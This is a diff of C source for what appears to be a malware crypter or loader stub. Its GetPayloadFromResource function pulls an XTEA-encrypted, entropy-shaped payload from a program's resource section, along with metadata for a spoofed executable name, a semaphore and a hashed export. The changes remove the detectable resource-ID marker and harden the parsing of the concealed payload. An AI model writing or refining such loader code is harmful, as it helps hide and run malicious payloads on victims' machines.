@@ -28,8 +28,8 @@ static BOOL CALLBACK EnumRcDataId(HMODULE hModule, LPCWSTR lpType, LPWSTR lpName
 /* GetPayloadFromResource
  *
  * Parses the 280-byte PAYLOAD_METADATA block appended after the entropy-shaped
- * (EntropyCodec) XTEA blob in the .rsrc section (RT_RCDATA, per-build integer
- * ID from g_PayloadResIdMarker).
+ * (EntropyCodec) XTEA blob in the .rsrc section (RT_RCDATA, found by
+ * enumeration — the stub has no resource-ID constant or build-time marker).
  *
  * blobSize in metadata is the DECODED XTEA blob size; the resource physically
  * holds blobSize*2 encoded bytes immediately before the metadata block.
@@ -164,10 +164,16 @@ BOOL GetPayloadFromResource(PBYTE*  ppRawPayload,
     DWORD  stubSize      = pMeta->stubSize;
     DWORD  origSize      = pMeta->origSize;
 
-    /* Sanity checks — encSize is the physical footprint of the blob in .rsrc */
+    /* Sanity checks — encSize is the physical footprint of the blob in .rsrc.
+     * The metadata block sits between the blob and the magic, so the encoded
+     * blob must fit strictly before metaOffset - sizeof(PAYLOAD_METADATA).
+     * blobSize is bounded below 2^31 so blobSize*2 cannot wrap. */
+    if (blobSize == 0 || blobSize > 0x7FFFFFFFu) { if (pdwError) *pdwError = 104; return FALSE; }
     DWORD encSize = blobSize * 2;
     DWORD metaOffset = (DWORD)(pMagicFound - fileBuffer) + 4;
-    if (blobSize == 0 || encSize >= metaOffset)   { if (pdwError) *pdwError = 104; return FALSE; }
+    if (metaOffset < (DWORD)sizeof(PAYLOAD_METADATA) ||
+        encSize > metaOffset - (DWORD)sizeof(PAYLOAD_METADATA))
+        { if (pdwError) *pdwError = 104; return FALSE; }
     if (stubSize == 0 || stubSize >= blobSize)    { if (pdwError) *pdwError = 105; return FALSE; }
 
     /* encoded blob starts immediately before the metadata block */
@@ -201,7 +207,7 @@ BOOL GetPayloadFromResource(PBYTE*  ppRawPayload,
     dll_indices[2] = pMeta->dll_idx[2];
 
     /* exportHash, exportArg, spoofExe, semaphoreName — passed through to Stub.
-     * Pointers point directly into the locked resource view (valid for process lifetime). */
+     * Pointers point into s_meta (the static decrypted copy), valid for process lifetime. */
     if (pdwExportHash)   *pdwExportHash   = exportHash;
     if (ppExportArg)     *ppExportArg     = pExportArgPtr;
     if (ppSpoofExe)      *ppSpoofExe      = pSpoofExePtr;
